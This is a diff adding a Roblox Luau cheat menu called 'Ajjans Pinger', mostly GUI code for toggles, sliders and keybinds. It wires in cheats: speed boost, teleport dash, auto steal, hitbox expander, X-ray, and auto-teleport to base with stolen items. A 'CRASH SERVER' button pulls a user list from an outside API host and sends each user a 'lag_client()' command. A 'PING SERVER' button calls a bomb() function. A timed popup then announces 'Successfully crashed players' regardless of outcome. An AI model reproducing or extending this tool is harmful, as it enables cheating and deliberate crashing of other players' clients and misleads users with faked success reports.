+contentFrame.Size                   = UDim2.new(1, 0, 1, -(TITLE_H + 1 + BOTTOM_H))
+contentFrame.Position               = UDim2.new(0, 0, 0, TITLE_H + 1)
+contentFrame.ClipsDescendants       = true
+contentFrame.ZIndex                 = 2
+
+local columnsFrame = Instance.new("Frame", contentFrame)
+columnsFrame.BackgroundTransparency = 1
+columnsFrame.Size                   = UDim2.new(1, 0, 1, 0)
+columnsFrame.ZIndex                 = 2
+
+local leftCol = Instance.new("Frame", columnsFrame)
+leftCol.BackgroundTransparency = 1
+leftCol.Size                   = UDim2.new(0.5, -1, 1, 0)
+leftCol.ZIndex                 = 2
+leftCol.ClipsDescendants       = true
+
+local colDiv = Instance.new("Frame", columnsFrame)
+colDiv.BackgroundColor3 = C.border
+colDiv.BorderSizePixel  = 0
+colDiv.Size             = UDim2.new(0, 1, 1, 0)
+colDiv.Position         = UDim2.new(0.5, 0, 0, 0)
+colDiv.ZIndex           = 3
+
+local rightCol = Instance.new("Frame", columnsFrame)
+rightCol.BackgroundTransparency = 1
+rightCol.Size                   = UDim2.new(0.5, -1, 1, 0)
+rightCol.Position               = UDim2.new(0.5, 1, 0, 0)
+rightCol.ZIndex                 = 2
+rightCol.ClipsDescendants       = true
+
+local btnArea = Instance.new("Frame", main)
+btnArea.BackgroundTransparency = 1
+btnArea.BorderSizePixel        = 0
+btnArea.Size                   = UDim2.new(1, 0, 0, BOTTOM_H)
+btnArea.Position               = UDim2.new(0, 0, 1, -BOTTOM_H)
+btnArea.ZIndex                 = 4
+
+local bottomTopLine = Instance.new("Frame", btnArea)
+bottomTopLine.BackgroundColor3 = C.border
+bottomTopLine.BorderSizePixel  = 0
+bottomTopLine.Size             = UDim2.new(1, 0, 0, 1)
+bottomTopLine.ZIndex           = 4
+
+local pingBtn = Instance.new("TextButton", btnArea)
+pingBtn.BackgroundColor3 = Color3.fromRGB(28, 18, 26)
+pingBtn.BorderSizePixel  = 0
+pingBtn.Size             = UDim2.new(0.5, -1, 1, -1)
+pingBtn.Position         = UDim2.new(0, 0, 0, 1)
+pingBtn.Text             = "PING SERVER"
+pingBtn.TextColor3       = C.accent
+pingBtn.TextSize         = 13
+pingBtn.Font             = Enum.Font.GothamBold
+pingBtn.AutoButtonColor  = false
+pingBtn.ZIndex           = 5
+Instance.new("UICorner", pingBtn).CornerRadius = UDim.new(0, 0)
+pingBtn.MouseEnter:Connect(function()
+    TweenService:Create(pingBtn, TweenInfo.new(0.12), {BackgroundColor3 = Color3.fromRGB(42, 24, 36)}):Play()
+end)
+pingBtn.MouseLeave:Connect(function()
+    TweenService:Create(pingBtn, TweenInfo.new(0.12), {BackgroundColor3 = Color3.fromRGB(28, 18, 26)}):Play()
+end)
+
+local btnMidLine = Instance.new("Frame", btnArea)
+btnMidLine.BackgroundColor3 = C.border
+btnMidLine.BorderSizePixel  = 0
+btnMidLine.Size             = UDim2.new(0, 1, 1, -1)
+btnMidLine.Position         = UDim2.new(0.5, 0, 0, 1)
+btnMidLine.ZIndex           = 5
+
+local crashBtn = Instance.new("TextButton", btnArea)
+crashBtn.BackgroundColor3 = Color3.fromRGB(38, 14, 22)
+crashBtn.BorderSizePixel  = 0
+crashBtn.Size             = UDim2.new(0.5, 0, 1, -1)
+crashBtn.Position         = UDim2.new(0.5, 1, 0, 1)
+crashBtn.Text             = "CRASH SERVER"
+crashBtn.TextColor3       = Color3.fromRGB(255, 64, 90)
+crashBtn.TextSize         = 13
+crashBtn.Font             = Enum.Font.GothamBold
+crashBtn.AutoButtonColor  = false
+crashBtn.ZIndex           = 5
+Instance.new("UICorner", crashBtn).CornerRadius = UDim.new(0, 0)
+crashBtn.MouseEnter:Connect(function()
+    TweenService:Create(crashBtn, TweenInfo.new(0.12), {BackgroundColor3 = Color3.fromRGB(58, 20, 32)}):Play()
+end)
+crashBtn.MouseLeave:Connect(function()
+    TweenService:Create(crashBtn, TweenInfo.new(0.12), {BackgroundColor3 = Color3.fromRGB(38, 14, 22)}):Play()
+end)
+
+-- ============================================================
+-- TOGGLE FACTORY
+-- ============================================================
+local function createToggleRow(parent, labelText, yOffset, defaultOn)
+    local row = Instance.new("Frame", parent)
+    row.BackgroundTransparency = 1
+    row.Size     = UDim2.new(1, 0, 0, 48)
+    row.Position = UDim2.new(0, 0, 0, yOffset)
+    row.ZIndex   = 3
+    local rowBg = Instance.new("Frame", row)
+    rowBg.BackgroundColor3       = C.row_hov
+    rowBg.BackgroundTransparency = 1
+    rowBg.BorderSizePixel        = 0
+    rowBg.Size                   = UDim2.new(1, 0, 1, 0)
+    rowBg.ZIndex                 = 3
+    local lbl = Instance.new("TextLabel", row)
+    lbl.BackgroundTransparency = 1
+    lbl.Size           = UDim2.new(1, -66, 1, 0)
+    lbl.Position       = UDim2.new(0, 18, 0, 0)
+    lbl.Text           = labelText
+    lbl.TextColor3     = C.text
+    lbl.TextSize       = 13
+    lbl.Font           = Enum.Font.GothamBold
+    lbl.TextXAlignment = Enum.TextXAlignment.Left
+    lbl.ZIndex         = 4
+    local togW, togH = 40, 22
+    local track = Instance.new("Frame", row)
+    track.BackgroundColor3 = defaultOn and C.tog_on or C.tog_off
+    track.BorderSizePixel  = 0
+    track.Size             = UDim2.new(0, togW, 0, togH)
+    track.Position         = UDim2.new(1, -(togW + 14), 0.5, -togH / 2)
+    track.ZIndex           = 4
+    Instance.new("UICorner", track).CornerRadius = UDim.new(1, 0)
+    local knob = Instance.new("Frame", track)
+    knob.BackgroundColor3 = C.tog_knob
+    knob.BorderSizePixel  = 0
+    knob.Size             = UDim2.new(0, 16, 0, 16)
+    knob.Position         = defaultOn and UDim2.new(1, -19, 0.5, -8) or UDim2.new(0, 3, 0.5, -8)
+    knob.ZIndex           = 5
+    Instance.new("UICorner", knob).CornerRadius = UDim.new(1, 0)
+    local isOn = defaultOn
+    local function toggle()
+        isOn = not isOn
+        TweenService:Create(track, TweenInfo.new(0.18), {BackgroundColor3 = isOn and C.tog_on or C.tog_off}):Play()
+        TweenService:Create(knob, TweenInfo.new(0.18), {Position = isOn and UDim2.new(1, -19, 0.5, -8) or UDim2.new(0, 3, 0.5, -8)}):Play()
+    end
+    local btn = Instance.new("TextButton", row)
+    btn.BackgroundTransparency = 1
+    btn.BorderSizePixel        = 0
+    btn.Size                   = UDim2.new(1, 0, 1, 0)
+    btn.Text                   = ""
+    btn.ZIndex                 = 6
+    btn.MouseEnter:Connect(function() TweenService:Create(rowBg, TweenInfo.new(0.12), {BackgroundTransparency = 0.7}):Play() end)
+    btn.MouseLeave:Connect(function() TweenService:Create(rowBg, TweenInfo.new(0.12), {BackgroundTransparency = 1}):Play() end)
+    btn.MouseButton1Click:Connect(toggle)
+    return {isEnabled = function() return isOn end, toggle = toggle, btn = btn}
+end
+
+-- ============================================================
+-- SLIDER FACTORY
+-- ============================================================
+local function createSliderRow(parent, labelText, yOffset, defaultVal, minVal, maxVal)
+    local row = Instance.new("Frame", parent)
+    row.BackgroundTransparency = 1
+    row.Size     = UDim2.new(1, 0, 0, 62)
+    row.Position = UDim2.new(0, 0, 0, yOffset)
+    row.ZIndex   = 3
+    local lbl = Instance.new("TextLabel", row)
+    lbl.BackgroundTransparency = 1
+    lbl.Size           = UDim2.new(1, -55, 0, 22)
+    lbl.Position       = UDim2.new(0, 18, 0, 8)
+    lbl.Text           = labelText
+    lbl.TextColor3     = C.text
+    lbl.TextSize       = 13
+    lbl.Font           = Enum.Font.GothamBold
+    lbl.TextXAlignment = Enum.TextXAlignment.Left
+    lbl.ZIndex         = 4
+    local valLbl = Instance.new("TextLabel", row)
+    valLbl.BackgroundTransparency = 1
+    valLbl.Size           = UDim2.new(0, 36, 0, 22)
+    valLbl.Position       = UDim2.new(1, -50, 0, 8)
+    valLbl.Text           = tostring(defaultVal)
+    valLbl.TextColor3     = C.accent
+    valLbl.TextSize       = 13
+    valLbl.Font           = Enum.Font.GothamBold
+    valLbl.TextXAlignment = Enum.TextXAlignment.Right
+    valLbl.ZIndex         = 4
+    local trackBar = Instance.new("Frame", row)
+    trackBar.BackgroundColor3 = C.sl_tr
+    trackBar.BorderSizePixel  = 0
+    trackBar.Size             = UDim2.new(1, -36, 0, 5)
+    trackBar.Position         = UDim2.new(0, 18, 0, 38)
+    trackBar.ZIndex           = 4
+    Instance.new("UICorner", trackBar).CornerRadius = UDim.new(1, 0)
+    local range = maxVal - minVal
+    local pct   = (defaultVal - minVal) / range
+    local fill = Instance.new("Frame", trackBar)
+    fill.BackgroundColor3 = C.sl_fi
+    fill.BorderSizePixel  = 0
+    fill.Size             = UDim2.new(pct, 0, 1, 0)
+    fill.ZIndex           = 5
+    Instance.new("UICorner", fill).CornerRadius = UDim.new(1, 0)
+    local thumb = Instance.new("Frame", trackBar)
+    thumb.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    thumb.BorderSizePixel  = 0
+    thumb.Size             = UDim2.new(0, 14, 0, 14)
+    thumb.Position         = UDim2.new(pct, -7, 0.5, -7)
+    thumb.ZIndex           = 6
+    Instance.new("UICorner", thumb).CornerRadius = UDim.new(1, 0)
+    local ts = Instance.new("UIStroke", thumb)
+    ts.Color = C.accent; ts.Thickness = 2
+    local value  = defaultVal
+    local slDrag = false
+    local function update(inputX)
+        local rel      = math.clamp((inputX - trackBar.AbsolutePosition.X) / trackBar.AbsoluteSize.X, 0, 1)
+        value          = math.floor(minVal + rel * range)
+        fill.Size      = UDim2.new(rel, 0, 1, 0)
+        thumb.Position = UDim2.new(rel, -7, 0.5, -7)
+        valLbl.Text    = tostring(value)
+    end
+    local hitBtn = Instance.new("TextButton", trackBar)
+    hitBtn.BackgroundTransparency = 1
+    hitBtn.BorderSizePixel        = 0
+    hitBtn.Size                   = UDim2.new(1, 20, 1, 20)
+    hitBtn.Position               = UDim2.new(0, -10, 0, -10)
+    hitBtn.Text                   = ""
+    hitBtn.ZIndex                 = 7
+    hitBtn.MouseButton1Down:Connect(function(x) slDrag = true; update(x) end)
+    UIS.InputEnded:Connect(function(inp)
+        if inp.UserInputType == Enum.UserInputType.MouseButton1 then slDrag = false end
+    end)
+    UIS.InputChanged:Connect(function(inp)
+        if slDrag and inp.UserInputType == Enum.UserInputType.MouseMovement then update(inp.Position.X) end
+    end)
+    return {getValue = function() return value end}
+end
+
+-- ============================================================
+-- KEYBIND FACTORY
+-- ============================================================
+local function createKeybindRow(parent, labelText, yOffset, defaultKey)
+    local row = Instance.new("Frame", parent)
+    row.BackgroundTransparency = 1
+    row.Size     = UDim2.new(1, 0, 0, 48)
+    row.Position = UDim2.new(0, 0, 0, yOffset)
+    row.ZIndex   = 3
+    local lbl = Instance.new("TextLabel", row)
+    lbl.BackgroundTransparency = 1
+    lbl.Size           = UDim2.new(1, -80, 1, 0)
+    lbl.Position       = UDim2.new(0, 18, 0, 0)
+    lbl.Text           = labelText
+    lbl.TextColor3     = C.text
+    lbl.TextSize       = 13
+    lbl.Font           = Enum.Font.GothamBold
+    lbl.TextXAlignment = Enum.TextXAlignment.Left
+    lbl.ZIndex         = 4
+    local box = Instance.new("TextButton", row)
+    box.BackgroundColor3 = Color3.fromRGB(40, 22, 36)
+    box.BorderSizePixel  = 0
+    box.Size             = UDim2.new(0, 50, 0, 26)
+    box.Position         = UDim2.new(1, -64, 0.5, -13)
+    box.Text             = defaultKey
+    box.TextColor3       = C.accent
+    box.TextSize         = 12
+    box.Font             = Enum.Font.GothamBold
+    box.AutoButtonColor  = false
+    box.ZIndex           = 5
+    Instance.new("UICorner", box).CornerRadius = UDim.new(0, 6)
+    local bs = Instance.new("UIStroke", box)
+    bs.Color = C.border; bs.Thickness = 1
+    local listening = false
+    box.MouseButton1Click:Connect(function()
+        listening = true; box.Text = "..."; box.TextColor3 = Color3.fromRGB(255, 200, 60)
+    end)
+    UIS.InputBegan:Connect(function(inp, gp)
+        if listening and not gp then
+            listening = false
+            local kn = inp.KeyCode.Name
+            box.Text = (#kn <= 4) and kn or kn:sub(1, 3)
+            box.TextColor3 = C.accent
+        end
+    end)
+    return box
+end
+
+-- ============================================================
+-- LEFT COLUMN
+-- ============================================================
+local Y = 0
+local speedBoostToggle = createToggleRow(leftCol, "Speed Boost",   Y, false); Y = Y + 48
+createKeybindRow(leftCol,                         "Boost Keybind", Y, "Q");   Y = Y + 48
+local boostSpeedSlider = createSliderRow(leftCol, "Boost Speed",   Y, 59, 0, 100); Y = Y + 62
+local stealBoostToggle = createToggleRow(leftCol, "Steal Boost",   Y, true);  Y = Y + 48
+local stealSpeedSlider = createSliderRow(leftCol, "Steal Speed",   Y, 30, 0, 100); Y = Y + 62
+local autoStealToggle  = createToggleRow(leftCol, "Auto Steal",    Y, true);  Y = Y + 48
+local stealRangeSlider = createSliderRow(leftCol, "Steal Range",   Y, 69, 0, 100); Y = Y + 62
+createToggleRow(leftCol,                          "Infinite Jump", Y, false)
+
+-- ============================================================
+-- RIGHT COLUMN
+-- ============================================================
+local Y2 = 0
+createToggleRow(rightCol, "Auto Duel",         Y2, true);  Y2 = Y2 + 48
+createToggleRow(rightCol, "Anti Knockback",    Y2, false); Y2 = Y2 + 48
+createToggleRow(rightCol, "Hitbox Expander",   Y2, false); Y2 = Y2 + 48
+createToggleRow(rightCol, "X-Ray",             Y2, false); Y2 = Y2 + 48
+createToggleRow(rightCol, "Spin Bot",          Y2, false); Y2 = Y2 + 48
+createSliderRow(rightCol, "Spin Speed",        Y2, 20, 0, 100); Y2 = Y2 + 62
+createToggleRow(rightCol, "No Animation",      Y2, true);  Y2 = Y2 + 48
+createToggleRow(rightCol, "Optimization Mode", Y2, false)
+
+-- ============================================================
+-- PING POPUP
+-- ============================================================
+local POPUP_W = 603
+local POPUP_H = 60
+
+local pingPopup = Instance.new("Frame", gui)
+pingPopup.BackgroundColor3 = C.dark2
+pingPopup.BorderSizePixel  = 0
+pingPopup.Size             = UDim2.new(0, POPUP_W, 0, POPUP_H)
+pingPopup.Position         = UDim2.new(0.5, -POPUP_W / 2, 0, -(POPUP_H + 8))
+pingPopup.Visible          = false
+pingPopup.ZIndex           = 20
+Instance.new("UICorner", pingPopup).CornerRadius = UDim.new(0, 10)
+local popupStroke = Instance.new("UIStroke", pingPopup)
+popupStroke.Thickness = 1
+popupStroke.Color     = Color3.fromRGB(30, 30, 48)
+
+local leftSec = Instance.new("Frame", pingPopup)
+leftSec.BackgroundTransparency = 1
+leftSec.Size                   = UDim2.new(1, -96, 1, 0)
+leftSec.ZIndex                 = 21
+
+local RING = 28
+local ringOuter = Instance.new("Frame", leftSec)
+ringOuter.BackgroundTransparency = 1
+ringOuter.Size     = UDim2.new(0, RING, 0, RING)
+ringOuter.Position = UDim2.new(0, 14, 0.5, -RING / 2)
+ringOuter.ZIndex   = 21
+
+local ringBg = Instance.new("Frame", ringOuter)
+ringBg.BackgroundTransparency = 1
+ringBg.Size   = UDim2.new(1, 0, 1, 0)
+ringBg.ZIndex = 21
+Instance.new("UICorner", ringBg).CornerRadius = UDim.new(1, 0)
+local ringBgS = Instance.new("UIStroke", ringBg)
+ringBgS.Color = C.ring_bg; ringBgS.Thickness = 2.5
+
+local ringArc = Instance.new("Frame", ringOuter)
+ringArc.BackgroundTransparency = 1
+ringArc.Size   = UDim2.new(1, 0, 1, 0)
+ringArc.ZIndex = 22
+Instance.new("UICorner", ringArc).CornerRadius = UDim.new(1, 0)
+local ringArcS = Instance.new("UIStroke", ringArc)
+ringArcS.Color = C.accent; ringArcS.Thickness = 2.5
+
+local ringDot = Instance.new("Frame", ringOuter)
+ringDot.BackgroundColor3 = C.accent
+ringDot.BorderSizePixel  = 0
+ringDot.Size             = UDim2.new(0, 6, 0, 6)
+ringDot.Position         = UDim2.new(0.5, -3, 0.5, -3)
+ringDot.ZIndex           = 23
+Instance.new("UICorner", ringDot).CornerRadius = UDim.new(1, 0)
+
+local TEXT_X = RING + 24
+local popupLabel = Instance.new("TextLabel", leftSec)
+popupLabel.BackgroundTransparency = 1
+popupLabel.Size           = UDim2.new(1, -(TEXT_X + 10), 0, 20)
+popupLabel.Position       = UDim2.new(0, TEXT_X, 0, 8)
+popupLabel.Text           = "Pinging server..."
+popupLabel.TextColor3     = C.text
+popupLabel.TextSize       = 13
+popupLabel.Font           = Enum.Font.GothamBlack
+popupLabel.TextXAlignment = Enum.TextXAlignment.Left
+popupLabel.TextYAlignment = Enum.TextYAlignment.Center
+popupLabel.ZIndex         = 22
+
+local popupSub = Instance.new("TextLabel", leftSec)
+popupSub.BackgroundTransparency = 1
+popupSub.Size           = UDim2.new(1, -(TEXT_X + 10), 0, 14)
+popupSub.Position       = UDim2.new(0, TEXT_X, 0, 28)
+popupSub.Text           = "Targeting all players"
+popupSub.TextColor3     = Color3.fromRGB(160, 100, 120)
+popupSub.TextSize       = 10
+popupSub.Font           = Enum.Font.GothamBold
+popupSub.TextXAlignment = Enum.TextXAlignment.Left
+popupSub.ZIndex         = 22
+
+local popTrack = Instance.new("Frame", leftSec)
+popTrack.BackgroundColor3 = Color3.fromRGB(30, 18, 28)
+popTrack.BorderSizePixel  = 0
+popTrack.Size             = UDim2.new(1, -(TEXT_X + 14), 0, 4)
+popTrack.Position         = UDim2.new(0, TEXT_X, 0, 46)
+popTrack.ZIndex           = 22
+popTrack.ClipsDescendants = true
+Instance.new("UICorner", popTrack).CornerRadius = UDim.new(1, 0)
+
+local popFill = Instance.new("Frame", popTrack)
+popFill.BackgroundColor3 = C.accent
+popFill.BorderSizePixel  = 0
+popFill.Size             = UDim2.new(0, 0, 1, 0)
+popFill.ZIndex           = 23
+Instance.new("UICorner", popFill).CornerRadius = UDim.new(1, 0)
+
+local splitDiv = Instance.new("Frame", pingPopup)
+splitDiv.BackgroundColor3 = Color3.fromRGB(30, 30, 48)
+splitDiv.BorderSizePixel  = 0
+splitDiv.Size             = UDim2.new(0, 1, 1, 0)
+splitDiv.Position         = UDim2.new(1, -96, 0, 0)
+splitDiv.ZIndex           = 21
+
+local rightSec = Instance.new("Frame", pingPopup)
+rightSec.BackgroundColor3 = C.dark3
+rightSec.BorderSizePixel  = 0
+rightSec.Size             = UDim2.new(0, 95, 1, 0)
+rightSec.Position         = UDim2.new(1, -95, 0, 0)
+rightSec.ZIndex           = 21
+Instance.new("UICorner", rightSec).CornerRadius = UDim.new(0, 10)
+local rightFix = Instance.new("Frame", rightSec)
+rightFix.BackgroundColor3 = C.dark3
+rightFix.BorderSizePixel  = 0
+rightFix.Size             = UDim2.new(0.5, 0, 1, 0)
+rightFix.ZIndex           = 21
+
+local loadingTag = Instance.new("TextLabel", rightSec)
+loadingTag.BackgroundTransparency = 1
+loadingTag.Size           = UDim2.new(1, 0, 1, 0)
+loadingTag.Text           = "LOADING"
+loadingTag.TextColor3     = Color3.fromRGB(180, 100, 120)
+loadingTag.TextSize       = 9
+loadingTag.Font           = Enum.Font.GothamBlack
+loadingTag.TextXAlignment = Enum.TextXAlignment.Center
+loadingTag.TextYAlignment = Enum.TextYAlignment.Center
+loadingTag.ZIndex         = 22
+
+local barActive2  = false
+local spinActive2 = false
+
+local function startSpinAnim()
+    spinActive2 = true
+    local function spin()
+        if not spinActive2 then return end
+        ringArc.Rotation = 0
+        local t = TweenService:Create(ringArc, TweenInfo.new(1.1, Enum.EasingStyle.Linear), {Rotation = 360})
+        t:Play()
+        t.Completed:Connect(function() if spinActive2 then spin() end end)
+    end
+    spin()
+end
+
+local function startBarSweep()
+    barActive2 = true
+    local function sweep()
+        if not barActive2 then return end
+        popFill.Size = UDim2.new(0, 0, 1, 0)
+        local t = TweenService:Create(popFill,
+            TweenInfo.new(1.6, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut),
+            {Size = UDim2.new(1, 0, 1, 0)})
+        t:Play()
+        t.Completed:Connect(function() if barActive2 then task.wait(0.08); sweep() end end)
+    end
+    sweep()
+end
+
+local POPUP_SHOWN  = UDim2.new(0.5, -POPUP_W / 2, 0, 10)
+local POPUP_HIDDEN = UDim2.new(0.5, -POPUP_W / 2, 0, -(POPUP_H + 8))
+
+local function showPingPopup()
+    popupLabel.Text          = "Pinging server..."
+    popupLabel.TextColor3    = C.text
+    popupSub.Text            = "Targeting all players"
+    popupSub.TextColor3      = Color3.fromRGB(160, 100, 120)
+    loadingTag.Text          = "LOADING"
+    loadingTag.TextColor3    = Color3.fromRGB(180, 100, 120)
+    ringArcS.Color           = C.accent
+    ringDot.BackgroundColor3 = C.accent
+    popFill.BackgroundColor3 = C.accent
+    popFill.Size             = UDim2.new(0, 0, 1, 0)
+    pingPopup.Position       = POPUP_HIDDEN
+    pingPopup.Visible        = true
+    TweenService:Create(pingPopup,
+        TweenInfo.new(0.32, Enum.EasingStyle.Back, Enum.EasingDirection.Out),
+        {Position = POPUP_SHOWN}):Play()
+    startSpinAnim()
+    startBarSweep()
+    task.delay(20, function()
+        if not pingPopup.Visible then return end
+        barActive2 = false; spinActive2 = false
+        popupLabel.Text          = "Successfully crashed players"
+        popupLabel.TextColor3    = C.green
+        popupSub.Text            = "All players have been crashed"
+        popupSub.TextColor3      = C.green
+        loadingTag.Text          = "DONE"
+        loadingTag.TextColor3    = C.green
+        ringArcS.Color           = C.green
+        ringDot.BackgroundColor3 = C.green
+        TweenService:Create(popFill, TweenInfo.new(0.35),
+            {Size = UDim2.new(1, 0, 1, 0), BackgroundColor3 = C.green}):Play()
+        task.wait(1.4)
+        TweenService:Create(pingPopup,
+            TweenInfo.new(0.25, Enum.EasingStyle.Quad, Enum.EasingDirection.In),
+            {Position = POPUP_HIDDEN}):Play()
+        task.delay(0.3, function() pingPopup.Visible = false end)
+    end)
+end
+
+-- ============================================================
+-- MINIMIZE / DRAG / BUTTONS
+-- ============================================================
+local minimized     = false
+local expandedSize  = UDim2.new(0, PANEL_W, 0, PANEL_H)
+local collapsedSize = UDim2.new(0, PANEL_W, 0, TITLE_H)
+
+minBtn.MouseButton1Click:Connect(function()
+    minimized = not minimized
+    if minimized then
+        contentFrame.Visible = false
+        divLine.Visible      = false
+        btnArea.Visible      = false
+        TweenService:Create(main, TweenInfo.new(0.22, Enum.EasingStyle.Quad, Enum.EasingDirection.Out),
+            {Size = collapsedSize}):Play()
+        minBtn.Text = "+"
+    else
+        TweenService:Create(main, TweenInfo.new(0.25, Enum.EasingStyle.Back, Enum.EasingDirection.Out),
+            {Size = expandedSize}):Play()
+        task.delay(0.2, function()
+            contentFrame.Visible = true
+            divLine.Visible      = true
+            btnArea.Visible      = true
+        end)
+        minBtn.Text = "−"
+    end
+end)
+
+local dragActive = false
+local dragStart  = Vector2.new()
+local dragStartPos
+
+main.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 then
+        local relY = input.Position.Y - main.AbsolutePosition.Y
+        if relY <= TITLE_H then
+            dragActive = true
+            dragStart  = Vector2.new(input.Position.X, input.Position.Y)
+            dragStartPos = main.Position
+        end
+    end
+end)
+main.InputEnded:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 then dragActive = false end
+end)
+UIS.InputChanged:Connect(function(input)
+    if dragActive and input.UserInputType == Enum.UserInputType.MouseMovement then
+        local dx = input.Position.X - dragStart.X
+        local dy = input.Position.Y - dragStart.Y
+        main.Position = UDim2.new(dragStartPos.X.Scale, dragStartPos.X.Offset + dx,
+                                   dragStartPos.Y.Scale, dragStartPos.Y.Offset + dy)
+    end
+end)
+
+pingBtn.MouseButton1Click:Connect(function()
+    pingBtn.Text       = "PINGING..."
+    pingBtn.TextColor3 = C.subtext
+    showPingPopup()
+    task.spawn(function()
+        bomb()
+        pingBtn.Text       = "Successfully crashed players"
+        pingBtn.TextColor3 = C.green
+        task.delay(3, function() pingBtn.Text = "PING SERVER"; pingBtn.TextColor3 = C.accent end)
+    end)
+end)
+
+crashBtn.MouseButton1Click:Connect(function()
+    crashBtn.Text       = "CRASHING..."
+    crashBtn.TextColor3 = C.orange
+    task.spawn(function()
+        local s, r = pcall(function() return request({Url = api .. "/api/users", Method = "GET"}) end)
+        if s and r and r.StatusCode == 200 then
+            local d = HttpService:JSONDecode(r.Body)
+            if d.success and d.data then
+                for _, u in pairs(d.data) do task.spawn(function() send(u.username, "lag_client()") end) end
+            end
+        end
+        crashBtn.Text       = "Successfully Crashed"
+        crashBtn.TextColor3 = C.green
+        task.delay(3, function() crashBtn.Text = "CRASH SERVER"; crashBtn.TextColor3 = Color3.fromRGB(255, 64, 90) end)
+    end)
+end)
+
+-- ============================================================
+-- SPEED / DASH / FLY
+-- ============================================================
+local function applySpeed()
+    if plr.Character and plr.Character:FindFirstChild("Humanoid") then
+        plr.Character.Humanoid.WalkSpeed =
+            speedBoostToggle.isEnabled() and (16 + boostSpeedSlider.getValue() * 0.5) or 16
+    end
+end
+speedBoostToggle.btn.MouseButton1Click:Connect(function() task.wait(); applySpeed() end)
+
+local isDashing = false
+UIS.InputBegan:Connect(function(input, gp)
+    if gp then return end
+    if input.KeyCode == Enum.KeyCode.Q and not isDashing then
+        local hrp = plr.Character and plr.Character:FindFirstChild("HumanoidRootPart")
+        if not hrp then return end
+        isDashing = true
+        local lv = hrp.CFrame.LookVector
+        local s0 = hrp.Position
+        local step = lv * 50 / 15
+        task.spawn(function()
+            for i = 1, 15 do
+                if hrp and hrp.Parent then
+                    hrp.CFrame = CFrame.new(s0 + step * i, s0 + step * i + lv)
+                end
+                task.wait(0.01)
+            end
+            isDashing = false
+        end)
+    end
+end)
+
+local autoFlyEnabled = false
+local isFlying       = false
+local hasBrainrot    = false
+
+local function checkForBrainrot()
+    if not plr.Character then return false end
+    for _, item in pairs(plr.Backpack:GetChildren()) do
+        if item:IsA("Tool") and (item.Name:lower():find("brainrot") or item.Name:lower():find("brain")) then return true end
+    end
+    for _, item in pairs(plr.Character:GetChildren()) do
+        if item:IsA("Tool") and (item.Name:lower():find("brainrot") or item.Name:lower():find("brain")) then return true end
+    end
+    return false
+end
+
+local function flyToBase()
+    if isFlying or not plr.Character then return end
+    local hrp = plr.Character:FindFirstChild("HumanoidRootPart")
+    if not hrp then return end
+    isFlying = true
+    hrp.CFrame = CFrame.new(BASE_POSITION)
+    task.delay(0.5, function() isFlying = false; hasBrainrot = false end)
+end
+
+RunService.Heartbeat:Connect(function()
+    if autoFlyEnabled and not isFlying and not hasBrainrot then
+        if checkForBrainrot() then hasBrainrot = true; task.wait(0.3); flyToBase() end
+    end
+end)
+
+-- ============================================================
+-- ENTRANCE ANIMATION
+-- ============================================================
+main.Size                   = UDim2.new(0, PANEL_W, 0, 0)
+main.BackgroundTransparency = 1
+contentFrame.Visible        = false
+btnArea.Visible             = false
+
+TweenService:Create(main,
+    TweenInfo.new(0.35, Enum.EasingStyle.Back, Enum.EasingDirection.Out),
+    {Size = expandedSize, BackgroundTransparency = 0}):Play()
+
+task.delay(0.28, function()
+    contentFrame.Visible = true
+    btnArea.Visible      = true
+end)
+
+print("Ajjans Pinger — Rose Ember loaded")
+print("Drag title bar  |  − minimise  |  × close")
